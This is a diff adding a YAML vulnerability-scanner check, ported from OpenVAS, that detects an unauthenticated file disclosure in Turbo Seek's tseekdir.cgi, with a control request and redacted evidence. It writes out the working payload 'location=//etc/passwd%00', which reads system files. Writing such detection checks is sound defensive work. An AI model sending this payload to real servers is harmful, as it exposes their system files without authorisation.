@@ -1,0 +1,143 @@
+# Turbo Seek tseekdir.cgi location parameter file disclosure (no CVE)
+#
+# The tseekdir.cgi script of Turbo Seek reads the file named by the "location"
+# query parameter; a trailing %00 cuts any suffix the script appends, so any file the
+# web server user can read is returned.
+#
+# Detection (benign, read-only): GET /cgi/tseekdir.cgi?location=//etc/passwd%00
+# must answer with a passwd line of the uid-0 account. The content of the file in
+# the reply confirms the disclosure. QoD 75.
+#
+# Improvements over the reference check (pre2008/turboseek_read_file.nasl):
+#   - A control request (same vector, a path in an absent random directory that
+#     still ends with etc/passwd) must come back WITHOUT passwd content and with the
+#     same HTTP status; a blanket responder is not reported (fail-closed).
+#   - The account name (unless "root"), password field and gecos of the uid-0
+#     line are redacted before they reach the finding.
+#
+# Ported from OpenVAS/Greenbone NVT pre2008/turboseek_read_file.nasl (GPL-2.0-only).
+uid: 227e0762-901e-43d8-aa10-a8b8e1d39374
+name: "Turbo Seek tseekdir.cgi arbitrary file disclosure"
+description: |
+  Tests Turbo Seek search engine installations for the unauthenticated file
+  disclosure in the location parameter of /cgi/tseekdir.cgi. The feed requests the
+  script with location set to /etc/passwd followed by %00; passwd content in the
+  reply confirms the disclosure. A control request for an absent random directory
+  through the same vector must not return passwd content, so a server that serves
+  the same content on every request is not reported. Only the world-readable
+  /etc/passwd is read. The account name (unless root), password field and gecos of
+  the uid-0 line are redacted from the evidence.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [turboseek, cgi, file-read, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: init-passwd-r
+    action: set_var
+    var_name: passwd_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-lin-proof
+    action: set_var
+    var_name: lin_proof
+    var_value: ""
+
+  - id: init-ctrl-r
+    action: set_var
+    var_name: ctrl_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl-hit
+    action: set_var
+    var_name: ctrl_hit
+    var_value: false
+
+  # Requests for one file through the vector.
+  - id: build-requests
+    action: script
+    code: |
+      let up = "/";
+      let absent = "/noctis-absent-" + oob_token + "/";
+      let p = "/cgi/tseekdir.cgi?location=";
+      let r = #{};
+      r.passwd = #{path: p + up + "etc/passwd%00"};
+      r.ctrl_passwd = #{path: p + absent + "etc/passwd%00"};
+      r.label = "/cgi/tseekdir.cgi with the location parameter";
+      r
+    store_as: rq
+
+  # ── Linux: /etc/passwd ───────────────────────────────────────────────────
+  - id: read-passwd
+    action: http_request
+    method: GET
+    path: "{{rq.passwd.path}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: passwd_r
+
+  # No on_match: the raw body must not become evidence.
+  # name:pw:0:gid:gecos:home:shell — only the name, gid and home:shell are captured.
+  - id: passwd-content
+    action: match
+    source: passwd_r.body
+    pattern: "(?m)(?:^|>)([^:\\r\\n<>]+):[^:\\r\\n]*:0:([0-9]+):[^:\\r\\n]*:([^:\\r\\n]*:[^:\\r\\n<]*)"
+    store_as: passwd_m
+
+  - id: passwd-redact
+    action: script
+    code: |
+      if passwd_m.matched && passwd_m.captures.len() > 2 {
+        let name = passwd_m.captures[0];
+        name.trim();
+        if name == "root" {
+          "root:<redacted>:0:" + passwd_m.captures[1] + ":<redacted>:" + passwd_m.captures[2]
+        } else {
+          "<redacted>:<redacted>:0:" + passwd_m.captures[1] + ":<redacted>:<redacted>"
+        }
+      } else { "" }
+    store_as: lin_proof
+
+  # ── Control: same vector, absent random directory, same file name at the
+  # end (a honeypot keying a fake file on the path suffix answers it too) ──
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{rq.ctrl_passwd.path}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'lin_proof != ""'
+    store_as: ctrl_r
+
+  - id: control-content
+    action: match
+    source: ctrl_r.body
+    pattern: "(?m)(?:^|>)[^:\\r\\n<>]+:[^:\\r\\n]*:0:[0-9]+:"
+    condition: 'lin_proof != ""'
+    on_match:
+      set_vars:
+        ctrl_hit: true
+
+  # ── Findings (control answered with the same status and stayed clean) ────
+  - id: report-passwd
+    action: match
+    source: lin_proof
+    pattern: "^(?:root|<redacted>):<redacted>:0:[0-9]+:"
+    condition: "ctrl_r.status != 0 && ctrl_r.status == passwd_r.status && ctrl_hit == false"
+    on_match:
+      finding:
+        title: "Turbo Seek tseekdir.cgi arbitrary file disclosure"
+        description: "An unauthenticated request to /cgi/tseekdir.cgi with a location parameter naming /etc/passwd returned the content of /etc/passwd, while the same request through an absent directory did not."
+        remediation: "Remove the Turbo Seek tseekdir.cgi script or make it accept only directory names from its own listing; never pass request input to a file read."
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "{{rq.label}} set to /etc/passwd returned /etc/passwd; control for an absent file returned no file content ({{lin_proof}})"
+      stop: true
